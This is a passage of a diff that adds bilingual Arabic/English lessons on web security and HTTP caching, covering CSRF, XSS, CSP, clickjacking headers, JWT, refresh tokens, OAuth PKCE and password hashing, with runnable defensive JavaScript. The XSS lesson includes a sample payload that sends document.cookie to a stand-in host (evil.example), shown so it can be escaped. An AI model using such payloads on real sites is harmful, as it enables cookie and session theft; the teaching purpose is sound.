+        "ar": "CSRF إن موقع خبيث يخلي متصفح الضحية يبعت طلب لموقعك، والمتصفح بيضيف الـ cookies أوتوماتيك فالطلب بيعدي كأنه من المستخدم. الحماية: SameSite cookies، CSRF token، والتشييك على `Origin`.",
+        "en": "CSRF is a malicious site making the victim's browser send a request to your site; the browser attaches cookies automatically, so it looks legitimate. Defences: SameSite cookies, CSRF tokens, and checking `Origin`."
+      },
+      "points": {
+        "ar": [
+          "- المهاجم مش بيشوف الـ response؛ هو بس عايز الـ side effect: تحويل فلوس أو تغيير email.",
+          "- **SameSite=Lax/Strict** بيمنع إرسال الـ cookie مع الـ POST اللي جاي من موقع تاني، وده خط دفاع قوي.",
+          "- **CSRF token**: قيمة random مربوطة بالـ session، بتتحط في الفورم أو header (`X-CSRF-Token`) والسيرفر يقارنها. Laravel بيعمل كده بـ `@csrf`.",
+          "- تشيّك على `Origin` (أو `Sec-Fetch-Site`) وترفض الطلبات اللي بتغير state لو جاية من origin مش معروف.",
+          "- متخليش `GET` يغير state أبدًا. ولو الـ auth بـ `Authorization: Bearer` header (مش cookie) فالـ CSRF مش مشكلة لأن المتصفح مش بيضيفه لوحده."
+        ],
+        "en": [
+          "- The attacker cannot read the response; they only want the side effect, like a money transfer or email change.",
+          "- **SameSite=Lax/Strict** stops the cookie from being sent with cross-site POSTs, a strong first line of defence.",
+          "- **CSRF token**: a random value tied to the session, embedded in forms or a header (`X-CSRF-Token`), compared by the server. Laravel does this with `@csrf`.",
+          "- Check `Origin` (or `Sec-Fetch-Site`) and reject state-changing requests from unknown origins.",
+          "- Never change state on `GET`. If auth uses an `Authorization: Bearer` header instead of cookies, CSRF does not apply, because browsers never add it automatically."
+        ]
+      },
+      "say": "CSRF abuses the fact that browsers attach cookies automatically: another site submits a form to our API and the request arrives with the user's session. I defend in layers: SameSite cookies, a CSRF token that an attacker cannot read, verifying the Origin header on state-changing requests, and never changing anything with GET.",
+      "example": {
+        "lang": "js",
+        "runnable": true,
+        "code": "// Server-side CSRF check for state-changing requests\nconst session = { id: 's1', csrfToken: crypto.randomUUID() };\nconst TRUSTED = new Set(['https://shop.example.com']);\n\nfunction checkCsrf(req) {\n  if (['GET', 'HEAD', 'OPTIONS'].includes(req.method)) return 'ok (safe method)';\n  const origin = req.headers.get('origin');\n  if (origin && !TRUSTED.has(origin)) return '403: untrusted origin ' + origin;\n  if (req.headers.get('sec-fetch-site') === 'cross-site') return '403: cross-site request';\n  if (req.headers.get('x-csrf-token') !== session.csrfToken) return '403: bad CSRF token';\n  return 'ok';\n}\n\nconst url = 'https://shop.example.com/account/email';\nconst legit = new Request(url, { method: 'POST', headers: {\n  Origin: 'https://shop.example.com', 'X-CSRF-Token': session.csrfToken } });\nconst attack = new Request(url, { method: 'POST', headers: {\n  Origin: 'https://evil.example' } });\nconst noToken = new Request(url, { method: 'POST', headers: {\n  Origin: 'https://shop.example.com' } });\n\nconsole.log('legit  :', checkCsrf(legit));\nconsole.log('attack :', checkCsrf(attack));\nconsole.log('noToken:', checkCsrf(noToken));\n"
+      }
+    },
+    {
+      "id": "http-l20",
+      "section": {
+        "ar": "أمان المتصفح",
+        "en": "Browser Security"
+      },
+      "title": {
+        "ar": "يعني إيه XSS؟ وإزاي CSP بتساعد؟",
+        "en": "What is XSS and how does CSP help?"
+      },
+      "short": {
+        "ar": "XSS إن المهاجم يحقن JavaScript يتنفذ في صفحتك عند مستخدمين تانيين. الحماية الأساسية escaping للـ output و sanitizing للـ HTML، و CSP طبقة تانية بتمنع تنفيذ scripts مش مسموح بيها.",
+        "en": "XSS is an attacker injecting JavaScript that runs in your page for other users. The main defence is output escaping and HTML sanitising; CSP is a second layer that blocks unapproved scripts."
+      },
+      "points": {
+        "ar": [
+          "- الأنواع: **Stored** (متخزن في الداتابيز زي comment)، **Reflected** (جاي من الـ URL ويترجع في الرد)، **DOM-based** (الـ JS نفسه بيحط input في `innerHTML`).",
+          "- الأثر: سرقة tokens من `localStorage`، تنفيذ actions باسم المستخدم، تغيير الصفحة.",
+          "- React بيعمل escape تلقائي للـ JSX، بس خلي بالك من `dangerouslySetInnerHTML` و `href={userUrl}` (ممكن يبقى `javascript:`). في Blade استخدم `{{ }}` مش `{!! !!}`.",
+          "- لو لازم تعرض HTML من المستخدم استخدم sanitizer زي DOMPurify.",
+          "- **CSP**: `Content-Security-Policy: script-src 'self' 'nonce-r4nd0m'` بيمنع الـ inline scripts والـ sources الغريبة. ابدأ بـ `Content-Security-Policy-Report-Only` عشان متكسرش الموقع. و `HttpOnly` cookies بتقلل الضرر."
+        ],
+        "en": [
+          "- Types: **stored** (saved in the DB, e.g. a comment), **reflected** (from the URL echoed back), **DOM-based** (client JS puts input into `innerHTML`).",
+          "- Impact: stealing tokens from `localStorage`, acting as the user, defacing the page.",
+          "- React escapes JSX automatically, but watch out for `dangerouslySetInnerHTML` and `href={userUrl}` (could be `javascript:`). In Blade use `{{ }}`, not `{!! !!}`.",
+          "- If you must render user HTML, run it through a sanitiser like DOMPurify.",
+          "- **CSP**: `Content-Security-Policy: script-src 'self' 'nonce-r4nd0m'` blocks inline scripts and unknown sources. Roll out with `Content-Security-Policy-Report-Only` first. `HttpOnly` cookies limit the damage."
+        ]
+      },
+      "say": "XSS happens when user input ends up executed as script in someone else's browser. The real fix is context-aware output escaping, which React and Blade do by default, plus sanitising any HTML we must render. On top of that I add a Content Security Policy with nonces so injected inline scripts will not run, and keep session cookies HttpOnly.",
+      "example": {
+        "lang": "js",
+        "runnable": true,
+        "code": "// 1) Escape untrusted text before putting it into HTML\nconst escapeHtml = (s) => s.replace(/[&<>\"']/g, (c) =>\n  ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '\"': '&quot;', \"'\": '&#39;' })[c]);\n\nconst comment = '<img src=x onerror=\"fetch(\\'https://evil.example?c=\\'+document.cookie)\">';\nconsole.log('unsafe:', '<p>' + comment + '</p>');\nconsole.log('safe  :', '<p>' + escapeHtml(comment) + '</p>');\n\n// 2) Only allow http(s) links from users (blocks javascript: URLs)\nfunction safeHref(input) {\n  try {\n    const u = new URL(input, 'https://app.example.com');\n    return ['http:', 'https:'].includes(u.protocol) ? u.href : '#';\n  } catch { return '#'; }\n}\nconsole.log(safeHref('javascript:alert(1)'), safeHref('/profile/42'));\n\n// 3) A strict CSP header with a per-response nonce\nconst nonce = btoa(String.fromCharCode(...crypto.getRandomValues(new Uint8Array(16))));\nconst csp = [\"default-src 'self'\", \"script-src 'self' 'nonce-\" + nonce + \"' 'strict-dynamic'\",\n  \"object-src 'none'\", \"base-uri 'self'\", \"frame-ancestors 'none'\"].join('; ');\nconsole.log(csp.replace(nonce, '<nonce>'));\n",
+        "try": {
+          "ar": "جرّب تمرر `JaVaScRiPt:alert(1)` لـ `safeHref` وشوف الـ URL parser بيتعامل معاها إزاي.",
+          "en": "Pass `JaVaScRiPt:alert(1)` to `safeHref` and see how the URL parser handles it."
+        }
+      }
+    },
+    {
+      "id": "http-l21",
+      "section": {
+        "ar": "أمان المتصفح",
+        "en": "Browser Security"
+      },
+      "title": {
+        "ar": "يعني إيه clickjacking؟ وإيه أهم الـ security headers؟",
+        "en": "What is clickjacking, and which security headers matter most?"
+      },
+      "short": {
+        "ar": "Clickjacking إن موقع تاني يحط موقعك في iframe شفاف ويخدع المستخدم يدوس على زرار فيه. الحل `Content-Security-Policy: frame-ancestors` (أو `X-Frame-Options` القديم). ومعاه headers زي HSTS و nosniff و Referrer-Policy.",
+        "en": "Clickjacking is another site loading yours in an invisible iframe and tricking the user into clicking a button. Fix it with `Content-Security-Policy: frame-ancestors` (or legacy `X-Frame-Options`), alongside HSTS, nosniff and Referrer-Policy."
+      },
+      "points": {
+        "ar": [
+          "- المهاجم بيعرض زرار \"اكسب جايزة\" وتحته بالظبط زرار \"امسح حسابي\" من موقعك في iframe بـ `opacity: 0`.",
+          "- `frame-ancestors 'none'` يمنع أي حد يعمل embed، أو `'self'` لنفس الموقع بس. `X-Frame-Options: DENY` لسه بيتحط للمتصفحات القديمة.",
+          "- `Strict-Transport-Security: max-age=31536000; includeSubDomains` يجبر HTTPS.",
+          "- `X-Content-Type-Options: nosniff` يمنع المتصفح يخمّن نوع الملف ويشغل ملف كأنه script.",
+          "- `Referrer-Policy: strict-origin-when-cross-origin` عشان الـ URLs الكاملة متتسربش، و `Permissions-Policy` يقفل الكاميرا والمايك والـ geolocation لو مش محتاجهم."
+        ],
+        "en": [
+          "- The attacker shows a \"Win a prize\" button with your \"Delete my account\" button exactly underneath, inside an iframe with `opacity: 0`.",
+          "- `frame-ancestors 'none'` forbids any embedding, `'self'` allows only your own site. `X-Frame-Options: DENY` is still added for old browsers.",
+          "- `Strict-Transport-Security: max-age=31536000; includeSubDomains` enforces HTTPS.",
+          "- `X-Content-Type-Options: nosniff` stops MIME sniffing that could execute a file as a script.",
+          "- `Referrer-Policy: strict-origin-when-cross-origin` avoids leaking full URLs, and `Permissions-Policy` disables camera, microphone or geolocation you do not use."
+        ]
+      },
+      "say": "Clickjacking is when an attacker frames our site invisibly and tricks users into clicking real buttons. The modern fix is the CSP frame-ancestors directive, with X-Frame-Options as a fallback. I usually ship a baseline of security headers together: HSTS, nosniff, a referrer policy, a permissions policy, and a CSP.",
+      "example": {
+        "lang": "bash",
+        "runnable": false,
+        "code": "# Baseline security headers (e.g. set in nginx or a Next.js/Express middleware)\nContent-Security-Policy: default-src 'self'; frame-ancestors 'none'; object-src 'none'\nX-Frame-Options: DENY\nStrict-Transport-Security: max-age=31536000; includeSubDomains; preload\nX-Content-Type-Options: nosniff\nReferrer-Policy: strict-origin-when-cross-origin\nPermissions-Policy: camera=(), microphone=(), geolocation=()\n\n# nginx\nadd_header Content-Security-Policy \"frame-ancestors 'none'\" always;\nadd_header Strict-Transport-Security \"max-age=31536000; includeSubDomains\" always;\n"
+      }
+    },
+    {
+      "id": "http-l22",
+      "section": {
+        "ar": "الـ Authentication",
+        "en": "Authentication"
+      },
+      "title": {
+        "ar": "Sessions ولا JWT؟ إيه الفرق وإمتى أستخدم كل واحد؟",
+        "en": "Sessions or JWT? What is the difference and when do you use each?"
+      },
+      "short": {
+        "ar": "في الـ session السيرفر بيخزن الـ state والـ client معاه id بس في cookie، فالـ revoke سهل. الـ JWT token موقّع فيه الـ claims نفسها، والسيرفر بيتحقق منه من غير storage، بس صعب تلغيه قبل ما يخلص.",
+        "en": "With sessions the server stores state and the client holds only an opaque id in a cookie, so revocation is easy. A JWT is a signed token containing the claims, verified without storage, but hard to revoke before it expires."
+      },
+      "points": {
+        "ar": [
+          "- **Session**: الـ session id عشوائي، والداتا في الـ server (Redis/DB). Logout أو ban = امسح الـ session. محتاج shared store لو عندك أكتر من server.",
+          "- **JWT** = `header.payload.signature` بـ base64url. الـ payload **مش متشفر**، أي حد يقدر يقراه، فمتحطش فيه secrets. التوقيع بس بيمنع التعديل.",
+          "- مميزات JWT: stateless، مناسب لـ microservices والـ mobile والـ third-party APIs. عيوبه: الإلغاء صعب (محتاج expiry قصير أو denylist)، حجمه كبير، وأي تغيير في الـ role مش بيبان لحد ما يتجدد.",
+          "- اتحقق دايمًا من التوقيع والـ `alg` (ارفض `none`)، و `exp` و `iss` و `aud`.",
+          "- رأيي: web app عادي على نفس الدومين → sessions بـ HttpOnly cookie. APIs لـ clients كتير أو services → JWT access tokens قصيرة العمر."
+        ],
+        "en": [
+          "- **Session**: a random session id; data lives on the server (Redis/DB). Logout or ban = delete the session. Needs a shared store with multiple servers.",
+          "- **JWT** = `header.payload.signature` in base64url. The payload is **not encrypted**; anyone can read it, so no secrets inside. The signature only prevents tampering.",
+          "- JWT pros: stateless, good for microservices, mobile and third-party APIs. Cons: hard to revoke (short expiry or a denylist), larger size, role changes do not apply until refresh.",
+          "- Always verify the signature and the `alg` (reject `none`), plus `exp`, `iss` and `aud`.",
+          "- My default: a classic same-domain web app → sessions in an HttpOnly cookie. APIs for many clients or services → short-lived JWT access tokens."
+        ]
+      },
+      "say": "With sessions, the server keeps the state and the browser just holds a random ID in an HttpOnly cookie, so logging someone out is instant. A JWT carries the user's claims signed by the server, so any service can verify it without a database lookup, but you cannot easily revoke it, so it must be short-lived. Also, the JWT payload is only encoded, not encrypted, so never put secrets in it.",
+      "example": {
+        "lang": "js",
+        "runnable": true,
+        "code": "const token = 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiI0MiIsIm5hbWUiOiJNb25hIEFsaSIsInJvbGUiOiJhZG1pbiIsImlhdCI6MTc2NzIyNTYwMCwiZXhwIjoxNzY3MjI2NTAwfQ.c2lnbmF0dXJlLW5vdC1jaGVja2VkLWhlcmU';\n\n// base64url -> base64 -> JSON (decoding is NOT verifying!)\nfunction decodePart(part) {\n  const b64 = part.replace(/-/g, '+').replace(/_/g, '/').padEnd(Math.ceil(part.length / 4) * 4, '=');\n  return JSON.parse(atob(b64));\n}\n\nconst [header, payload] = token.split('.').slice(0, 2).map(decodePart);\nconsole.log('header :', header);\nconsole.log('payload:', payload);\n\nconst iso = (s) => new Date(s * 1000).toISOString();\nconsole.log('issued :', iso(payload.iat));\nconsole.log('expires:', iso(payload.exp), '(' + (payload.exp - payload.iat) / 60 + ' min)');\nconsole.log('expired now?', Date.now() / 1000 > payload.exp);\n// Anyone can read this, so never put passwords or secrets in a JWT.\n",
+        "try": {
+          "ar": "غيّر `role` في الـ payload لـ `user` واعمل encode تاني بـ `btoa`؛ لاحظ إن التوقيع هو اللي هيكشف التلاعب على السيرفر.",
+          "en": "Change `role` to `user` and re-encode with `btoa`; note it is the signature check on the server that catches the tampering."
+        }
+      }
+    },
+    {
+      "id": "http-l23",
+      "section": {
+        "ar": "الـ Authentication",
+        "en": "Authentication"
+      },
+      "title": {
+        "ar": "إيه هي الـ access و refresh tokens؟ وفين أخزن الـ tokens في الـ frontend؟",
+        "en": "What are access and refresh tokens, and where should a frontend store tokens?"
+      },
+      "short": {
+        "ar": "الـ access token عمره قصير (دقايق) وبيتبعت مع كل API call. الـ refresh token عمره أطول وبيستخدم بس عشان تجيب access token جديد. الأأمن: الـ refresh في HttpOnly Secure cookie والـ access في الـ memory، مش في localStorage.",
+        "en": "The access token is short-lived (minutes) and sent with every API call. The refresh token lives longer and is used only to get a new access token. Safest: refresh token in an HttpOnly Secure cookie, access token in memory, not localStorage."
+      },
+      "points": {
+        "ar": [
+          "- العمر القصير للـ access token (5–15 دقيقة) بيقلل الضرر لو اتسرق، والـ refresh بيخلي المستخدم ميعملش login كل شوية.",
+          "- **Refresh token rotation**: كل refresh بيرجع refresh token جديد ويلغي القديم؛ ولو القديم اتستخدم تاني يبقى اتسرق، فتلغي العيلة كلها (reuse detection).",
+          "- **localStorage**: سهل بس أي JS على الصفحة يقدر يقراه، فأي XSS = سرقة الـ token.",
+          "- **HttpOnly cookie**: الـ JS مش بيشوفه، بس لازم تحمي من CSRF (SameSite + token). **Memory**: بيضيع مع الـ refresh وبتجدده من الـ cookie.",
+          "- الأقوى للـ SPAs: **BFF** (Backend-for-Frontend) يمسك الـ tokens على السيرفر والمتصفح معاه session cookie بس."
+        ],
+        "en": [
+          "- A short access-token lifetime (5–15 minutes) limits damage if stolen; the refresh token avoids constant logins.",
+          "- **Refresh token rotation**: each refresh returns a new refresh token and invalidates the old one; if an old one is reused, it was stolen, so revoke the whole family (reuse detection).",
+          "- **localStorage**: easy, but any script on the page can read it, so any XSS means a stolen token.",
+          "- **HttpOnly cookie**: invisible to JS, but you must defend against CSRF (SameSite + token). **Memory**: lost on reload, so restore it via the refresh cookie.",
+          "- Strongest option for SPAs: a **BFF** (Backend-for-Frontend) that keeps tokens server-side while the browser holds only a session cookie."
+        ]
+      },
+      "say": "The access token is short-lived and goes in the Authorization header of each API call. When it expires, the client calls a refresh endpoint with the refresh token, which is long-lived, stored in an HttpOnly, Secure, SameSite cookie, and rotated on every use. I avoid localStorage for tokens because any XSS could read them; I keep the access token in memory or use a backend-for-frontend.",
+      "example": {
+        "lang": "bash",
+        "runnable": false,
+        "code": "# 1) API call with an expired access token\nGET /api/orders\nAuthorization: Bearer eyJ...old\n-> 401 Unauthorized  (WWW-Authenticate: Bearer error=\"invalid_token\")\n\n# 2) Refresh: the refresh token travels in an HttpOnly cookie\nPOST /auth/refresh\nCookie: refresh=rt_old_51ab\n\nHTTP/1.1 200 OK\nSet-Cookie: refresh=rt_new_93cd; Path=/auth/refresh; Secure; HttpOnly; SameSite=Strict; Max-Age=2592000\nContent-Type: application/json\n\n{\"access_token\": \"eyJ...new\", \"expires_in\": 900}\n\n# 3) Retry the original request with the new access token (kept in memory)\nGET /api/orders\nAuthorization: Bearer eyJ...new\n-> 200 OK\n\n# If rt_old_51ab is ever used again -> reuse detected -> revoke all sessions\n"
+      }
+    },
+    {
+      "id": "http-l24",
+      "section": {
+        "ar": "الـ Authentication",
+        "en": "Authentication"
+      },
+      "title": {
+        "ar": "اشرح OAuth 2.0 و OpenID Connect. وإيه هو Authorization Code مع PKCE؟",
+        "en": "Explain OAuth 2.0 and OpenID Connect. What is the Authorization Code flow with PKCE?"
+      },
+      "short": {
+        "ar": "OAuth 2.0 للـ authorization: إنك تدّي تطبيق صلاحية محدودة على API باسمك من غير ما تدّيله الباسورد. OIDC طبقة فوقه للـ authentication بتضيف ID token فيه هوية المستخدم. الـ flow الموصى بيه: Authorization Code + PKCE.",
+        "en": "OAuth 2.0 is about authorization: granting an app limited access to an API on your behalf without sharing your password. OIDC adds authentication on top with an ID token describing the user. The recommended flow is Authorization Code + PKCE."
+      },
+      "points": {
+        "ar": [
+          "- الأدوار: resource owner (المستخدم)، client (تطبيقك)، authorization server (Google/Auth0/Keycloak)، resource server (الـ API).",
+          "- **Authorization Code + PKCE**: التطبيق يعمل `code_verifier` عشوائي ويبعت `code_challenge = BASE64URL(SHA256(verifier))`، المستخدم يسجل دخول، يرجع `code`، والتطبيق يبدّله بالـ tokens ومعاه الـ verifier. كده لو حد سرق الـ code مش هيقدر يستخدمه.",
+          "- `state` بيحمي من CSRF في الـ callback، و `nonce` بيربط الـ ID token بالطلب.",
+          "- **Client Credentials**: machine-to-machine من غير مستخدم. **Device Code**: للـ TV والـ CLI.",
+          "- الـ **Implicit** و **Password grant** بقوا deprecated (OAuth 2.1). و \"Login with Google\" ده OIDC: الـ ID token (JWT) للـ login، والـ access token لنداء الـ APIs."
+        ],
+        "en": [
+          "- Roles: resource owner (the user), client (your app), authorization server (Google/Auth0/Keycloak), resource server (the API).",
+          "- **Authorization Code + PKCE**: the app creates a random `code_verifier`, sends `code_challenge = BASE64URL(SHA256(verifier))`, the user logs in, a `code` comes back, and the app exchanges it plus the verifier for tokens. A stolen code is useless without the verifier.",
+          "- `state` protects the callback from CSRF, and `nonce` binds the ID token to the request.",
+          "- **Client Credentials**: machine-to-machine, no user. **Device Code**: TVs and CLIs.",
+          "- **Implicit** and **Password** grants are deprecated (OAuth 2.1). \"Login with Google\" is OIDC: the ID token (a JWT) is for login, the access token is for calling APIs."
+        ]
+      },
+      "say": "OAuth 2 is a delegation protocol: the user lets my app access an API with a scoped token, without giving me their password. OpenID Connect sits on top and adds an ID token, so I also learn who the user is. For web, mobile and SPAs I use the Authorization Code flow with PKCE, where a one-time code is exchanged for tokens along with a secret verifier, and for service-to-service calls I use Client Credentials.",
+      "example": {
+        "lang": "js",
+        "runnable": true,
+        "code": "// PKCE: code_challenge = BASE64URL(SHA-256(code_verifier))\nconst base64url = (bytes) =>\n  btoa(String.fromCharCode(...new Uint8Array(bytes))).replace(/\\+/g, '-').replace(/\\//g, '_').replace(/=+$/, '');\n\nasync function challengeFor(verifier) {\n  const digest = await crypto.subtle.digest('SHA-256', new TextEncoder().encode(verifier));\n  return base64url(digest);\n}\n\n// Test vector from RFC 7636, appendix B\nconst verifier = 'dBjftJeZ4CVP-mB92K27uhbUJU1p1r_wW1gFWFOEjXk';\nconsole.log(await challengeFor(verifier));\n// E9Melhoa2OwvFrEMTJguCHaoeK1t8URWbuGJSstw-cM\n\n// Step 1: the browser is redirected to the authorization server\nconst auth = new URL('https://auth.example.com/authorize');\nauth.search = new URLSearchParams({\n  response_type: 'code',\n  client_id: 'my-spa',\n  redirect_uri: 'https://app.example.com/callback',\n  scope: 'openid profile email',\n  state: 'xyz123',\n  code_challenge: await challengeFor(verifier),\n  code_challenge_method: 'S256',\n});\nconsole.log(auth.href);\n\n// Step 2 (later): POST /token with grant_type=authorization_code, code, code_verifier\n",
+        "try": {
+          "ar": "اعمل verifier عشوائي بـ `crypto.getRandomValues(new Uint8Array(32))` و `base64url` واحسب الـ challenge بتاعه.",
+          "en": "Generate a random verifier with `crypto.getRandomValues(new Uint8Array(32))` and `base64url`, then compute its challenge."
+        }
+      }
+    },
+    {
+      "id": "http-l25",
+      "section": {
+        "ar": "الـ Authentication",
+        "en": "Authentication"
+      },
+      "title": {
+        "ar": "إزاي تخزن الباسوردات بأمان؟",
+        "en": "How do you store passwords securely?"
+      },
+      "short": {
+        "ar": "عمرك ما تخزنها plain أو encrypted أو بـ hash سريع زي MD5/SHA-256. استخدم password hashing function بطيئة ومعاها salt زي Argon2id أو bcrypt، وقارن بـ constant time.",
+        "en": "Never store passwords in plain text, encrypted, or with a fast hash like MD5/SHA-256. Use a slow, salted password-hashing function such as Argon2id or bcrypt, and compare in constant time."
+      },
+      "points": {
+        "ar": [
+          "- الـ hash السريع ممكن الـ GPU يجرّب بيه مليارات الباسوردات في الثانية، فالـ brute force سهل.",
+          "- الـ **salt** عشوائي ومختلف لكل مستخدم: نفس الباسورد يطلع hash مختلف، وبيقتل الـ rainbow tables. بيتخزن جنب الـ hash عادي.",
+          "- الخوارزميات: **Argon2id** (الأفضل حاليًا، memory-hard)، **bcrypt** (cost 10–12، وخلي بالك بياخد أول 72 byte بس)، scrypt، و PBKDF2 (لو محتاج FIPS، حوالي 600k iterations مع SHA-256).",
+          "- الـ encryption غلط هنا لأنه قابل يترجع لو المفتاح اتسرق؛ الـ hash one-way.",
+          "- Laravel: `Hash::make()` و `Hash::check()` و `Hash::needsRehash()` عشان ترفع الـ cost بعدين. وضيف rate limiting على الـ login."
+        ],
+        "en": [
+          "- With a fast hash, a GPU can try billions of guesses per second, so brute force is easy.",
+          "- A random, per-user **salt** makes identical passwords hash differently and defeats rainbow tables. It is stored next to the hash.",
+          "- Algorithms: **Argon2id** (current best, memory-hard), **bcrypt** (cost 10–12; note it only uses the first 72 bytes), scrypt, and PBKDF2 (for FIPS, around 600k iterations with SHA-256).",
+          "- Encryption is wrong here because it is reversible if the key leaks; hashing is one-way.",
+          "- Laravel: `Hash::make()`, `Hash::check()` and `Hash::needsRehash()` to raise the cost later. Add rate limiting on login too."
+        ]
+      },
+      "say": "Passwords should be hashed, never encrypted, with an algorithm that is deliberately slow and salted, like Argon2id or bcrypt. The unique salt means two users with the same password get different hashes, and the work factor makes brute-forcing a leaked database very expensive. I also compare hashes in constant time and rehash when we raise the cost.",
+      "example": {
+        "lang": "js",
+        "runnable": true,
+        "code": "// PBKDF2 via Web Crypto (Argon2id/bcrypt need a library, same idea)\nconst enc = new TextEncoder();\nconst hex = (buf) => [...new Uint8Array(buf)].map((b) => b.toString(16).padStart(2, '0')).join('');\n\nasync function hashPassword(password, salt = crypto.getRandomValues(new Uint8Array(16)), iterations = 600000) {\n  const key = await crypto.subtle.importKey('raw', enc.encode(password), 'PBKDF2', false, ['deriveBits']);\n  const bits = await crypto.subtle.deriveBits({ name: 'PBKDF2', hash: 'SHA-256', salt, iterations }, key, 256);\n  return { salt: hex(salt), iterations, hash: hex(bits) };\n}\n\nconst a = await hashPassword('Secret#2026');\nconst b = await hashPassword('Secret#2026');\nconsole.log('same password, different hashes:', a.hash !== b.hash);\nconsole.log('stored record:', 'pbkdf2_sha256$' + a.iterations + '$' + a.salt.slice(0, 8) + '...$' + a.hash.slice(0, 8) + '...');\n\n// Verify: recompute with the stored salt, compare in constant time\nconst fromHex = (h) => new Uint8Array(h.match(/../g).map((x) => parseInt(x, 16)));\nfunction safeEqual(x, y) {\n  if (x.length !== y.length) return false;\n  let diff = 0;\n  for (let i = 0; i < x.length; i++) diff |= x.charCodeAt(i) ^ y.charCodeAt(i);\n  return diff === 0;\n}\nasync function verify(password, rec) {\n  const again = await hashPassword(password, fromHex(rec.salt), rec.iterations);\n  return safeEqual(again.hash, rec.hash);\n}\nconsole.log('correct password:', await verify('Secret#2026', a));\nconsole.log('wrong password  :', await verify('secret#2026', a));\n",
+        "try": {
+          "ar": "قيس الوقت بـ `performance.now()` مع 1000 iteration ومع 600000 وشوف ليه البطء مقصود.",
+          "en": "Time it with `performance.now()` at 1000 vs 600000 iterations and see why slowness is the point."
+        }
+      }
+    },
+    {
+      "id": "http-l26",
+      "section": {
+        "ar": "الـ Caching والأداء",
+        "en": "Caching & Performance"
+      },
+      "title": {
+        "ar": "اشرح Cache-Control. وإيه الفرق بين no-cache و no-store؟",
+        "en": "Explain Cache-Control. What is the difference between no-cache and no-store?"
+      },
+      "short": {
+        "ar": "`Cache-Control` بيقول مين يخزن الرد وقد إيه. `no-cache` يعني خزّن بس اسأل السيرفر قبل كل استخدام (revalidate)، و `no-store` يعني متخزنش خالص.",
+        "en": "`Cache-Control` says who may cache a response and for how long. `no-cache` means store it but revalidate with the server before each use; `no-store` means never store it."
+      },
+      "points": {
+        "ar": [
+          "- `max-age=N`: الرد fresh لمدة N ثانية. `s-maxage`: نفس الفكرة بس للـ shared caches (CDN/proxy).",
+          "- `public`: أي cache يخزنه. `private`: المتصفح بس، مش الـ CDN (داتا خاصة بالمستخدم).",
+          "- `no-cache` ≠ \"متعملش cache\": بيخزن بس بيعمل revalidation بالـ ETag فممكن ياخد `304` سريع. `no-store` للداتا الحساسة (بنوك، صفحات فيها بيانات شخصية).",
+          "- `immutable`: الملف مش هيتغير، فالمتصفح ميعملش revalidate حتى مع reload. `stale-while-revalidate=60`: اعرض القديم وجدّد في الخلفية. `must-revalidate`: بعد ما يبقى stale ممنوع تستخدمه من غير تشييك.",
+          "- استراتيجية شائعة: الـ assets اللي في اسمها hash (`app.3f9a.js`) → `public, max-age=31536000, immutable`؛ الـ HTML → `no-cache`؛ الـ API الخاصة → `private, no-store` أو `private, no-cache`."
+        ],
+        "en": [
+          "- `max-age=N`: fresh for N seconds. `s-maxage`: the same but for shared caches (CDN/proxy).",
+          "- `public`: any cache may store it. `private`: only the browser, not a CDN (user-specific data).",
+          "- `no-cache` ≠ \"don't cache\": it stores but revalidates with the ETag, often getting a fast `304`. `no-store` is for sensitive data (banking, personal pages).",
+          "- `immutable`: the file will never change, so no revalidation even on reload. `stale-while-revalidate=60`: serve stale while refreshing in the background. `must-revalidate`: once stale, never use without checking.",
+          "- Common strategy: hashed assets (`app.3f9a.js`) → `public, max-age=31536000, immutable`; HTML → `no-cache`; private API data → `private, no-store` or `private, no-cache`."
+        ]
+      },
+      "say": "Cache-Control tells browsers and CDNs whether they can store a response and for how long. The classic confusion is no-cache versus no-store: no-cache still stores the response but must revalidate it with the server before using it, while no-store forbids storing it at all. My usual setup is long-lived immutable caching for hashed assets, no-cache for HTML, and private or no-store for user data.",
+      "example": {
+        "lang": "js",
+        "runnable": true,
+        "code": "function parseCacheControl(value) {\n  const out = {};\n  for (const part of value.split(',')) {\n    const [k, v] = part.trim().toLowerCase().split('=');\n    out[k] = v === undefined ? true : Number(v);\n  }\n  return out;\n}\n\n// Can a cache serve this response without asking the server?\nfunction decide(cacheControl, ageSeconds, isSharedCache = false) {\n  const cc = parseCacheControl(cacheControl);\n  if (cc['no-store']) return 'do not store';\n  if (isSharedCache && cc.private) return 'shared cache must not store';\n  if (cc['no-cache']) return 'stored, but revalidate every time';\n  const maxAge = isSharedCache && cc['s-maxage'] !== undefined ? cc['s-maxage'] : cc['max-age'] ?? 0;\n  if (ageSeconds < maxAge) return 'fresh -> serve from cache';\n  if (cc['stale-while-revalidate'] && ageSeconds < maxAge + cc['stale-while-revalidate']) return 'stale -> serve + revalidate in background';\n  return 'stale -> revalidate (If-None-Match)';\n}\n\nconst cases = [\n  ['public, max-age=31536000, immutable', 3600, false],\n  ['no-cache', 5, false],\n  ['private, no-store', 0, false],\n  ['private, max-age=60', 10, true],\n  ['public, max-age=60, s-maxage=600', 300, true],\n  ['max-age=60, stale-while-revalidate=30', 75, false],\n  ['max-age=60', 120, false],\n];\nfor (const [cc, age, shared] of cases) {\n  console.log((shared ? '[CDN] ' : '[browser] ') + cc + ' @' + age + 's -> ' + decide(cc, age, shared));\n}\n"
+      }
+    },
+    {
+      "id": "http-l27",
+      "section": {
+        "ar": "الـ Caching والأداء",
+        "en": "Caching & Performance"
+      },
+      "title": {
+        "ar": "إيه هو ETag و Last-Modified؟ وإزاي الـ 304 Not Modified بيشتغل؟",
+        "en": "What are ETag and Last-Modified, and how does 304 Not Modified work?"
+      },
+      "short": {
+        "ar": "دول validators. السيرفر يبعت `ETag` (بصمة للمحتوى) أو `Last-Modified`، والمتصفح يرجع يسأل بـ `If-None-Match` أو `If-Modified-Since`؛ لو المحتوى ماتغيرش السيرفر يرد `304` من غير body.",
+        "en": "They are validators. The server sends an `ETag` (a content fingerprint) or `Last-Modified`; the browser later asks with `If-None-Match` or `If-Modified-Since`, and if nothing changed the server replies `304` with no body."
+      },
+      "points": {
+        "ar": [
+          "- الـ 304 بيوفر الـ bandwidth ووقت الـ download، بس لسه فيه round trip، فهو مكمّل لـ `max-age` مش بديل.",
+          "- `ETag` أدق من `Last-Modified` (اللي دقته ثانية بس). **Strong** `\"abc\"` يعني نفس البايتات؛ **weak** `W/\"abc\"` يعني نفس المعنى (مثلا بعد compression مختلف).",
+          "- الـ ETag غالبًا hash للمحتوى أو version من الداتابيز.",
